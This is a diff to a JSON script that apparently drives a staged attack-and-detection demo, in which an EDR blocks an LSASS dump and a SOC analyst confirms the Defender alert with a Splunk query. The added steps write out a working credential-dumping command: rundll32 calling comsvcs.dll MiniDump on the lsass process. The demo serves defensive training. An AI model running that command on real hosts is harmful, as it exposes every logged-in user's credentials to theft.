@@ -4,7 +4,7 @@
   {
    "do": "cue",
    "label": "The fast way",
-   "text": "Every password in use sits in one process: LSASS. He reaches for its memory.",
+   "text": "Every password in use sits in one process: LSASS. He reaches straight for its memory.",
    "side": "atk"
   },
   {
@@ -26,7 +26,38 @@
   },
   {
    "do": "wait",
-   "s": 1
+   "s": 6
+  },
+  {
+   "do": "type",
+   "text": "$p=(Get-Process lsass).Id"
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 6
+  },
+  {
+   "do": "type",
+   "text": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"
+  },
+  {
+   "do": "key",
+   "keys": "Return"
+  },
+  {
+   "do": "wait",
+   "s": 6
+  },
+  {
+   "do": "cue",
+   "label": "The door is guarded",
+   "text": "The EDR cut him off at the word. A careful man does not push a guarded door twice.",
+   "side": "atk",
+   "status": "BLOCKED"
   },
   {
    "do": "focus",
@@ -39,7 +70,7 @@
   },
   {
    "do": "type",
-   "text": "Invoke-AtomicTest T1003.001 -TestNumbers 2"
+   "text": "cls"
   },
   {
    "do": "key",
@@ -47,23 +78,31 @@
   },
   {
    "do": "wait",
-   "s": 16
+   "s": 7
   },
   {
-   "do": "cue",
-   "label": "The door is guarded",
-   "text": "The EDR cut him off. A careful man does not push a guarded door twice.",
-   "side": "atk",
-   "status": "BLOCKED"
+   "do": "type",
+   "text": "Get-MpThreatDetection | Sort-Object InitialDetectionTime | Select-Object -Last 1 ThreatID, @{n='Action';e={$_.RemediationAction}}, InitialDetectionTime | Format-List"
+  },
+  {
+   "do": "key",
+   "keys": "Return"
   },
   {
    "do": "wait",
    "s": 7
   },
   {
+   "do": "run",
+   "session": "analyst",
+   "win": "analyst@soc - RASD",
+   "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1003.001-2.at",
+   "cut": true
+  },
+  {
    "do": "expect",
    "spl": "index=defender host=FS01 (EventCode=1116 OR EventCode=1117 OR \"<EventID>1116</EventID>\" OR \"<EventID>1117</EventID>\") _time>={t0}",
-   "timeout": 150,
+   "timeout": 210,
    "least": 1
   }
  ]
